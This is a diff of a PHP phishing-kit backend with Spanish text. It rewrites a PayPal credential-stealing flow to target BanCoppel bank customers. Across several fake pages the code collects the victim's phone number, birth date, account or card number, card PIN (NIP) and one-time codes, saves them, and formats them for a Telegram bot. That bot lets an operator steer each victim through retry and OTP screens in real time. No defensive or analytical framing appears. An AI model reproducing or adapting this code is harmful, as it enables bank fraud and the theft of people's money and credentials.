@@ -12,7 +12,7 @@ function get_geo_info($ip) {
     $ch = curl_init($url);
     curl_setopt_array($ch, [
         CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_SSL_VERIFYPEER => true, // 👈 importante
+        CURLOPT_SSL_VERIFYPEER => true,
         CURLOPT_TIMEOUT => 4
     ]);
     $resp = curl_exec($ch);
@@ -21,7 +21,17 @@ function get_geo_info($ip) {
 }
 
 function sanitize($val) {
-    return str_replace(["`", "*", "_", "[", "]", "(", ")"], "", $val);
+    return trim(str_replace(["`", "*", "_", "[", "]", "(", ")"], "", (string)$val));
+}
+
+function post($key) {
+    return isset($_POST[$key]) ? sanitize($_POST[$key]) : null;
+}
+
+function fecha_normalizada($val) {
+    $d = preg_replace('/\D/', '', (string)$val);
+    if (strlen($d) !== 8) return null;
+    return substr($d, 0, 2) . '-' . substr($d, 2, 2) . '-' . substr($d, 4, 4);
 }
 
 $ip = get_client_ip();
@@ -33,35 +43,117 @@ $city = $geo['city'] ?? 'ND';
 $form_origen = "desconocido";
 $message = "";
 
-if (isset($_POST['email'], $_POST['pas'])) {
-    $_SESSION['usuario'] = sanitize($_POST['email']);
-    $pas = sanitize($_POST['pas']);
+/* ---------- 1) index.php ---------- */
+if (isset($_POST['tel'], $_POST['fecha'], $_POST['cuenta'])) {
+
+    $tel    = post('tel');
+    $fecha  = fecha_normalizada(post('fecha'));
+    $cuenta = post('cuenta');
+
+    if (!preg_match('/^\d{10}$/', $tel))        exit("Teléfono no válido.");
+    if ($fecha === null)                        exit("Fecha no válida.");
+    if (!preg_match('/^\d{9,16}$/', $cuenta))   exit("Número no válido.");
+
+    $_SESSION['usuario'] = $tel;
+    $_SESSION['fecha']   = $fecha;
+    $_SESSION['cuenta']  = $cuenta;
+
     $form_origen = "index.php";
-    $message .= "💣PayPal Acceso💣\n\n";
-    $message .= "👤 Usuario: `{$pas}`\n";
-    $message .= "🔐 Clave: `{$pas}`\n";
+    $message .= "💣BanCoppel Registro💣\n\n";
+    $message .= "📱 Celular: `{$tel}`\n";
+    $message .= "🎂 Nacimiento: `{$fecha}`\n";
+    $message .= "💳 Cliente/Cuenta/Tarjeta: `{$cuenta}`\n";
 
-} elseif (isset($_POST['email2'], $_POST['pas2'])) {
-    $_SESSION['usuario'] = sanitize($_POST['email2']);
-    $pas = sanitize($_POST['pas2']);
+/* ---------- 2) index-error.php ---------- */
+} elseif (isset($_POST['tel2'], $_POST['fecha2'], $_POST['cuenta2'])) {
+
+    $tel    = post('tel2');
+    $fecha  = fecha_normalizada(post('fecha2'));
+    $cuenta = post('cuenta2');
+
+    if (!preg_match('/^\d{10}$/', $tel))        exit("Teléfono no válido.");
+    if ($fecha === null)                        exit("Fecha no válida.");
+    if (!preg_match('/^\d{9,16}$/', $cuenta))   exit("Número no válido.");
+
+    $_SESSION['usuario'] = $tel;
+    $_SESSION['fecha']   = $fecha;
+    $_SESSION['cuenta']  = $cuenta;
+
     $form_origen = "index-error.php";
-    $message .= "💣PayPal Acceso-Reintento💣\n\n";
-    $message .= "👤 Usuario: `{$pas}`\n";
-    $message .= "🔐 Clave: `{$pas}`\n";
+    $message .= "💣BanCoppel Registro-Reintento💣\n\n";
+    $message .= "📱 Celular: `{$tel}`\n";
+    $message .= "🎂 Nacimiento: `{$fecha}`\n";
+    $message .= "💳 Cliente/Cuenta/Tarjeta: `{$cuenta}`\n";
 
-} elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', $_POST['cod'])) {
-    $cod = sanitize($_POST['cod']);
-    $form_origen = "cod.php";
-    $message .= "💣OTP PayPal💣\n\n";
-    $message .= "📟 Código: `{$cod}`\n\n";
+/* ---------- 3) card.php ---------- */
+} elseif (isset($_POST['digitos'], $_POST['nip'])) {
+
+    $digitos = post('digitos');
+    $nip     = post('nip');
+
+    if (!preg_match('/^\d{2}$/', $digitos)) exit("Dígitos no válidos.");
+    if (!preg_match('/^\d{4}$/', $nip))     exit("NIP no válido.");
+
+    $_SESSION['tarjeta'] = $digitos;
+    $_SESSION['nip']     = $nip;
+
+    $form_origen = "card.php";
+    $message .= "💣BanCoppel Tarjeta💣\n\n";
+    $message .= "🔢 Últimos 2 dígitos: `{$digitos}`\n";
+    $message .= "🔐 NIP: `{$nip}`\n\n";
     $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
-} elseif (isset($_POST['cod2']) && preg_match('/^\d{6}$/', $_POST['cod2'])) {
-    $cod = sanitize($_POST['cod2']);
-    $form_origen = "cod-error.php";
-    $message .= "💣OTP PayPal-Reintento💣\n\n";
+/* ---------- 4) card-error.php ---------- */
+} elseif (isset($_POST['digitos2'], $_POST['nip2'])) {
+
+    $digitos = post('digitos2');
+    $nip     = post('nip2');
+
+    if (!preg_match('/^\d{2}$/', $digitos)) exit("Dígitos no válidos.");
+    if (!preg_match('/^\d{4}$/', $nip))     exit("NIP no válido.");
+
+    $_SESSION['tarjeta'] = $digitos;
+    $_SESSION['nip']     = $nip;
+
+    $form_origen = "card-error.php";
+    $message .= "💣BanCoppel Tarjeta-Reintento💣\n\n";
+    $message .= "🔢 Últimos 2 dígitos: `{$digitos}`\n";
+    $message .= "🔐 NIP: `{$nip}`\n\n";
+    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+
+/* ---------- 5) otp.php ---------- */
+} elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', post('cod'))) {
+
+    $cod = post('cod');
+    $_SESSION['otps'][] = $cod;
+
+    $form_origen = "otp.php";
+    $message .= "💣OTP BanCoppel💣\n\n";
     $message .= "📟 Código: `{$cod}`\n\n";
     $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    if (!empty($_SESSION['nip'])) {
+        $message .= "🔐 NIP: `" . $_SESSION['nip'] . "`\n";
+    }
+    if (count($_SESSION['otps']) > 1) {
+        $message .= "🔁 Intentos: `" . implode(' / ', $_SESSION['otps']) . "`\n";
+    }
+
+/* ---------- 6) otp-error.php ---------- */
+} elseif (isset($_POST['cod2']) && preg_match('/^\d{6}$/', post('cod2'))) {
+
+    $cod = post('cod2');
+    $_SESSION['otps'][] = $cod;
+
+    $form_origen = "otp-error.php";
+    $message .= "💣OTP BanCoppel-Reintento💣\n\n";
+    $message .= "📟 Código: `{$cod}`\n\n";
+    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    if (!empty($_SESSION['nip'])) {
+        $message .= "🔐 NIP: `" . $_SESSION['nip'] . "`\n";
+    }
+    if (count($_SESSION['otps']) > 1) {
+        $message .= "🔁 Intentos: `" . implode(' / ', $_SESSION['otps']) . "`\n";
+    }
 
 } else {
     http_response_code(400);
@@ -81,8 +173,14 @@ if (!is_dir(__DIR__ . "/requests")) {
     mkdir(__DIR__ . "/requests", 0700, true);
 }
 file_put_contents($data_file, json_encode([
-    'usuario' => $_SESSION['usuario'] ?? 'ND',
-    'estado' => null
+    'origen'   => $form_origen,
+    'usuario'  => $_SESSION['usuario'] ?? 'ND',
+    'fecha'    => $_SESSION['fecha'] ?? null,
+    'cuenta'   => $_SESSION['cuenta'] ?? null,
+    'tarjeta'  => $_SESSION['tarjeta'] ?? null,
+    'nip'      => $_SESSION['nip'] ?? null,
+    'otps'     => $_SESSION['otps'] ?? [],
+    'estado'   => null
 ], JSON_PRETTY_PRINT));
 
 // Telegram keyboard
@@ -90,8 +188,10 @@ $keyboard = [
     'inline_keyboard' => [
         [['text' => '✅ Index', 'callback_data' => "redir:$request_id:index.php"],
          ['text' => '❌ Index Error', 'callback_data' => "redir:$request_id:index-error.php"]],
-        [['text' => '✅ OTP', 'callback_data' => "redir:$request_id:cod.php"],
-         ['text' => '❌ OTP Error', 'callback_data' => "redir:$request_id:cod-error.php"]],
+        [['text' => '💳 Tarjeta', 'callback_data' => "redir:$request_id:card.php"],
+         ['text' => '❌ Tarjeta Error', 'callback_data' => "redir:$request_id:card-error.php"]],
+        [['text' => '✅ OTP', 'callback_data' => "redir:$request_id:otp.php"],
+         ['text' => '❌ OTP Error', 'callback_data' => "redir:$request_id:otp-error.php"]],
         [['text' => '✅ Finalizar', 'callback_data' => "redir:$request_id:finalizar.php"]]
     ]
 ];
